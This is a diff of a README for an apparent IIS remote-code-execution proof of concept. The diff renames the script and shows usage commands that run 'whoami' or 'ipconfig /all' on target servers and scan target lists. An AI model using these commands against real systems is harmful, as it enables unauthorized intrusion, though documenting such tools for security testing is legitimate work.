@@ -28,22 +28,22 @@ confirms execution via a nonce-tagged `X-NemesIIS` response header.
 
 ```bash
 # simplest — run "whoami" on the target
-python3 nemesiis_poc.py -t http://192.168.1.50
+python3 poc.py -t http://192.168.1.50
 
 # HTTPS target with a self-signed certificate (very common on IIS)
-python3 nemesiis_poc.py -t https://192.168.1.50 -k
+python3 poc.py -t https://192.168.1.50 -k
 
 # run a different command
-python3 nemesiis_poc.py -t http://192.168.1.50 -c "ipconfig /all"
+python3 poc.py -t http://192.168.1.50 -c "ipconfig /all"
 
 # scan a list of targets
-python3 nemesiis_poc.py -f targets.txt -c whoami
+python3 poc.py -f targets.txt -c whoami
 
 # see the exact requests without sending anything
-python3 nemesiis_poc.py -t http://192.168.1.50 --dry-run
+python3 poc.py -t http://192.168.1.50 --dry-run
 
 # full HTTP responses for troubleshooting
-python3 nemesiis_poc.py -t http://192.168.1.50 -v
+python3 poc.py -t http://192.168.1.50 -v
 ```
 
 ## Output you'll see
